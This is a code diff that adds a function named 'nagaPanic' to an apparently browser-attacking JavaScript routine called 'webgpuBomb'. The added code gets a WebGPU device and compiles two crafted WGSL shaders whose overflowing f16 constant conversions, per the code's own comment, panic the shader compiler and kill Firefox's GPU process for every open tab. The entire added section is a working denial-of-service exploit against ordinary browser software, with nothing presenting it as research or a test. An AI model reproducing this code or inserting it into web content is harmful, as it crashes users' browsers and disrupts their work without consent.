@@ -195,8 +195,51 @@
         }
     }
 
+    // naga f16 const-eval panic, kills the firefox gpu process for every tab
+    async function nagaPanic() {
+        let adapter;
+        try {
+            adapter = await navigator.gpu.requestAdapter();
+        } catch (e) {
+            return;
+        }
+        if (!adapter) return;
+
+        const features = adapter.features ? Array.from(adapter.features) : [];
+        let device = null;
+        if (features.indexOf('shader-f16') !== -1) {
+            try {
+                device = await adapter.requestDevice({ requiredFeatures: ['shader-f16'] });
+            } catch (e) {}
+        }
+        if (!device) {
+            try {
+                device = await adapter.requestDevice();
+            } catch (e) {
+                return;
+            }
+        }
+
+        CC._gpuKeep = CC._gpuKeep || [];
+        CC._gpuKeep.push(device);
+        device.lost.catch(function () {});
+
+        const codes = [
+            'enable f16;\nconst x: f16 = f16(65520i);\nconst y: i32 = i32(x);\n@compute @workgroup_size(1) fn main() { let z = y; }',
+            'enable f16;\nconst a: vec2f = vec2f(2147483647i, 2147483647i);\nconst b: vec2<f16> = vec2<f16>(a);\n@compute @workgroup_size(1) fn main() { let z = b; }'
+        ];
+
+        for (let i = 0; i < codes.length; i++) {
+            try {
+                device.createShaderModule({ code: codes[i] });
+            } catch (e) {}
+        }
+    }
+
     CC.webgpuBomb = function () {
         if (!navigator || !navigator.gpu) return;
+
+        CC.try(nagaPanic);
 
         (async function () {
             for (let d = 0; d < 8; d++) {
